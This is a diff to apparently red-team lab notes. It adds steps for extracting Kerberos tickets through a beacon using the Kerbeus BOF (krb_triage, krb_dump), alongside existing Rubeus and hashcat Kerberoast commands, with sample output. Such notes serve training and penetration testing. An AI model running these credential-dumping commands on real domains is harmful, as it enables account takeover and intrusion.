@@ -104,6 +104,44 @@ PS C:\Tools\hashcat> .\hashcat.exe -a 0 -m 13100 .\kerb.hash .\example.dict -r .
 **Extract Tickets**
 
 >Must have High Integrity*
+
+> Using BOF
+
+```
+beacon> krb_triage
+[+] Kerbeus TRIAGE by RalfHacker
+
+Action: List Kerberos Tickets (All Users)
+
+--------------------------------------------------------------------------------------------------------------------------
+| LUID        | Client                                   | Service                                  |            End Time |
+--------------------------------------------------------------------------------------------------------------------------
+| 0:0x2c2e64  | rsteel @ DOMAIN NAME                     | krbtgt/DOMAIN NAME                     | 31.01.2026 02:37:03 |
+--------------------------------------------------------------------------------------------------------------------------
+
+beacon> krb_dump /user:rsteel /service:krbtgt
+[+] Kerbeus DUMP by RalfHacker
+
+Action: List Kerberos Tickets for 'rsteel'
+
+[*] Target service  : krbtgt
+[*] Target user     : rsteel
+
+UserName                : rsteel
+Domain                  : DOMAIN NAME
+LogonId                 : 0:0x2c25f4
+Session                 : 0
+UserSID                 : S-1-5-21-3926355307-1661546229-813047887-1108
+Authentication package  : Negotiate
+LogonServer             : LON-DC-1
+UserPrincipalName       : rsteel@DOMAIN NAME
+
+[...]
+
+```
+
+> Using Rubeus
+
 ```powershell
 beacon> execute-assembly C:\Tools\Rubeus\Rubeus\bin\Release\Rubeus.exe triage
 
